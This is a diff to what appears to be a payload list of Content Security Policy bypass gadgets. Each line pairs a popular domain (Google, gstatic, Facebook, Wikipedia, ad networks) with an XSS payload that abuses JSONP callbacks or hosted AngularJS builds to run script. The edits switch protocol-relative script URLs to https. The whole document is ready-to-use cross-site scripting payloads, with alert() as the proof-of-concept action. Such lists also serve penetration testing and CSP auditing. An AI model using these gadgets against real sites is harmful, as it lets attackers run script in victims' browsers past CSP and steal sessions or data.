@@ -139,7 +139,7 @@ dreamwater.com.tr	<script src="https://dreamwater.com.tr/wp-json?_jsonp=window.a
 drivefrontend-pa.clients6.google.com	<script src="https://drivefrontend-pa.clients6.google.com/v1/changes:getLargestChangeId?callback=alert(1)"></script>
 dynamic.criteo.com	<script src="https://dynamic.criteo.com/js/ld/s2s.js?p=1&c=1&j=alert"></script>
 e.cquotient.com	<script src="https://e.cquotient.com/recs/bflp-Wells/cart_recomender?callback=alert"></script>
-elysiumwebsite.s3.amazonaws.com	<body ng-app ng-csp><script src="//elysiumwebsite.s3.amazonaws.com/uploads/blog-media/rockstar/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+elysiumwebsite.s3.amazonaws.com	<body ng-app ng-csp><script src="https://elysiumwebsite.s3.amazonaws.com/uploads/blog-media/rockstar/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 en.wikipedia.org	<script src="https://en.wikipedia.org/w/api.php?action=opensearch&format=json&limit=5&callback=window.alert&search=renniepak"></script>
 eu.battle.net	<script src="https://eu.battle.net/support/update/json?callback=window.alert"></script>
 fast.wistia.com	<script src="https://fast.wistia.com/embed/medias/o75jtw7654.json?callback=window.alert"></script>
@@ -155,13 +155,13 @@ global.apis.naver.com	<script src="https://global.apis.naver.com/commentBox/cbox
 go.dev	<script src="https://go.dev/blog/.json?jsonp=window.alert"></script>
 go.recordedfuture.com	<script src="https://go.recordedfuture.com/index.php/form/getForm?munchkinId=x&form=1&callback=alert"></script>
 go.snyk.io	<script src="https://go.snyk.io/index.php/form/getForm?munchkinId=677-THP-415&form=1461&callback=alert"></script>
-google.com	<script src="https://google.com/complete/search?client=chrome&jsonp=alert(1)"></script>
+google.com	<script src="https://google.com/complete/search?client=chrome&jsonp=alert"></script>
 google.ru	<script src="https://google.ru/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 graph.facebook.com	<script src="https://graph.facebook.com/?id=1337&callback=window.alert"></script>
 graph.instagram.com	<script src=https://graph.instagram.com/logging_client_events?callback=window.alert></script>
 graph.whatsapp.net	<script src="https://graph.whatsapp.net/wa_qpl_data?callback=window.alert"></script>
 gravatar.com	<script src="https://gravatar.com/930fc2e7cd239606c398bff5b5fc12e7.json?callback=window.alert"></script>
-gstatic.com	<body ng-app ng-csp><script src="//gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+gstatic.com	<body ng-app ng-csp><script src="https://gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 gstatic.com	<script src='https://gstatic.com/recaptcha/about/js/main.min.js'></script><img src=x ng-on-error='$event.target.ownerDocument.defaultView.alert(1)'>
 gum.criteo.com	<script src="https://gum.criteo.com/sync?c=123&r=2&a=1&j=window.alert"></script>
 hcaptcha.com	<script src="https://hcaptcha.com/1/api.js?onload=alert&render=explicit"></script>
@@ -174,7 +174,7 @@ improvedigital.com	<script src="https://improvedigital.com/wp-json?_jsonp=window
 ims-na1.adobelogin.com	<script src="https://ims-na1.adobelogin.com/ims/validate_token/v1?callback=alert"></script>
 info.cloudflare.com	<script src="https://info.cloudflare.com//index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>
 info.elastic.co	<script src="https://info.elastic.co/index.php/form/getForm?munchkinId=813-MAM-392&form=6196&callback=alert"></script>
-inno.blob.core.windows.net	<body ng-app ng-csp><script src="//inno.blob.core.windows.net/new/libs/AngularJS/1.2.1/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+inno.blob.core.windows.net	<body ng-app ng-csp><script src="https://inno.blob.core.windows.net/new/libs/AngularJS/1.2.1/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 investor.coinbase.com	<script src="https://investor.coinbase.com/feed/People.svc/GetPeopleList?callback=confirm(document.domain);"></script>
 ipinfo.io	<script src="https://ipinfo.io/?format=jsonp&callback=alert"></script>
 ipv4.d.adroll.com	<script src="https://ipv4.d.adroll.com/user_attrs?jsonp=window.alert(window.origin)"></script>
@@ -278,7 +278,7 @@ soundcloud.com	<script src="https://soundcloud.com/oembed?format=js&callback=ale
 speller.yandex.net	<script src="https://speller.yandex.net/services/spellservice.json/checkText?text=123&callback=alert(1)"></script>
 srv.buysellads.com	<script src="https://srv.buysellads.com/ads/CEBICK3M.json?callback=alert"></script>
 srv.carbonads.net	<script src="https://srv.carbonads.net/ads/x.json?callback=alert"></script>
-ssl.gstatic.com	<body ng-app ng-csp><script src="//ssl.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+ssl.gstatic.com	<body ng-app ng-csp><script src="https://ssl.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 sso.bytedance.com	<script src="https://sso.bytedance.com/watermark/?callback=window.alert"></script>
 st3.zoom.us	<script src="https://st3.zoom.us/static/6.2.7600/js/lib/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 static.parastorage.com	<body ng-app ng-csp><script src="https://static.parastorage.com/services/third-party/angularjs/1.4.5/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
@@ -353,7 +353,7 @@ www.googleapis.com	<script src="https://www.googleapis.com/blogger/v3/blogs/1/po
 www.googleapis.com	<script src="https://www.googleapis.com/books/v1/volumes?q=bug+bounty&callback=alert(1)"></script>
 www.googleapis.com	<script src="https://www.googleapis.com/customsearch/v1?callback=alert(1)"></script>
 www.googletagmanager.com	<script src="https://www.googletagmanager.com/debug/api/vtinfo?gtm_auth=a-0uanYFkML7e3v7Vmxpwg&env_id=env-8&public_id=GTM-TWMCBFD&templates=&callback=alert"></script>
-www.gstatic.com	<body ng-app ng-csp><script src="//www.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+www.gstatic.com	<body ng-app ng-csp><script src="https://www.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 www.gstatic.com	<script src='https://www.gstatic.com/recaptcha/about/js/main.min.js'></script><img src=x ng-on-error='$event.target.ownerDocument.defaultView.alert(1)'>
 www.hcaptcha.com	<script src="https://www.hcaptcha.com/1/api.js?onload=alert&render=explicit"></script>
 www.indexexchange.com	<script src="https://www.indexexchange.com/wp-json?_jsonp=window.alert"></script>
@@ -381,6 +381,6 @@ yandex.st	<script src="https://yandex.st/jquery/1.8.2/jquery.min.js"></script><s
 yastat.net	<script src="https://yastat.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 yastatic.net	<script src="https://yastatic.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 yoast.com	<script src="https://yoast.com/wp-json?_jsonp=window.alert"></script>
-yuedust.yuedu.126.net	<body ng-app ng-csp><script src="//yuedust.yuedu.126.net/js/components/angular/angular.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+yuedust.yuedu.126.net	<body ng-app ng-csp><script src="https://yuedust.yuedu.126.net/js/components/angular/angular.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 yugiohmonstrosdeduelo.blogspot.com	<script src="https://yugiohmonstrosdeduelo.blogspot.com/feeds/posts/summary?callback=alert"></script>
 zhike.help.360.cn	<script src="https://zhike.help.360.cn/api/v1/robotWindow?callback=alert(1)-"></script>
